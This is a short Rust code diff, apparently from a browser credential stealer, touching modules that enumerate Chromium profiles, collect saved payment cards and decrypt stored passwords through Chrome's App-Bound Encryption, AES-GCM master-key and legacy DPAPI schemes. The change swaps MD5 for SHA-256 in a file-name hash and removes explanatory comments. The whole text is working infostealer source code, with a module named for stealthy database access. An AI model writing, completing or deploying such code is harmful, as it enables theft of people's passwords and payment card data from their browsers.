@@ -3,7 +3,7 @@ use crate::sqlite_stealth;
 use crate::config::CollectOpts;
 use std::fs;
 use std::path::{Path, PathBuf};
-use md5::{Md5, Digest};
+use sha2::{Sha256, Digest};
 
 struct ChromiumProfile {
     name: &'static str,
@@ -58,7 +58,7 @@ fn profile_dirs(root: &Path) -> Vec<PathBuf> {
 }
 
 fn unique_suffix(p: &Path) -> String {
-    let mut h = Md5::new();
+    let mut h = Sha256::new();
     h.update(p.to_string_lossy().as_bytes());
     format!("{:x}", h.finalize())[..8].to_string()
 }
@@ -200,12 +200,10 @@ fn cards(prof: &ChromiumProfile, dir: &Path, base: &PathBuf, mk: &Option<Vec<u8>
 
 fn decrypt_pw(enc: &[u8], master: &Option<Vec<u8>>) -> Option<String> {
     if enc.is_empty() { return None; }
-    // v20 = ABE (Chrome 127+)
     if enc.starts_with(b"v20") {
         let pt = abe_decrypt(enc)?;
         return String::from_utf8(pt).ok();
     }
-    // v10/v11 = AES-GCM (Chrome v80+)
     if enc.len() > 15 && (enc.starts_with(b"v10") || enc.starts_with(b"v11")) {
         let key = master.as_ref()?;
         let nonce = &enc[3..15];
@@ -213,7 +211,6 @@ fn decrypt_pw(enc: &[u8], master: &Option<Vec<u8>>) -> Option<String> {
         let pt = aes_gcm_decrypt(key, nonce, ct)?;
         return String::from_utf8(pt).ok();
     }
-    // legacy DPAPI
     let pt = dpapi_decrypt(enc)?;
     String::from_utf8(pt).ok()
 }
